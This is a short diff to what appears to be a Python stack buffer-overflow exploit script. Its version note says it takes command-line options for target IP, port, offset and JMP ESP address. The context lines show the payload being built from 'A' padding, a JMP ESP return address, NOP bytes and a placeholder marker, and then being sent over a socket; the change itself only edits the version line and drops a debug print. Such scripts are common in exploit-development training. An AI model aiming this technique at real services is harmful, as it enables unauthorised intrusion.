@@ -35,7 +35,7 @@ AUTHOR
     Sorathiya Viral - https://github.com/Sorathiya-Viral
 
 VERSION
-    1.0 (2026-02-07) - Added command-line options for IP, PORT, OFFSET, and JMP ESP address to make the script more flexible and reusable.
+    2.0 (2026-02-15)
     """)
     sys.exit(0)
 
@@ -86,8 +86,6 @@ def main(TARGET_IP, TARGET_PORT, offset, JMP_ESP):
     padding = b"A" * offset
     marker  = b"\x90" * 16 + b"BBBBCCCCDDDD"
     payload = padding + JMP_ESP + marker
-
-    print(payload)
 
     s = None
     try:
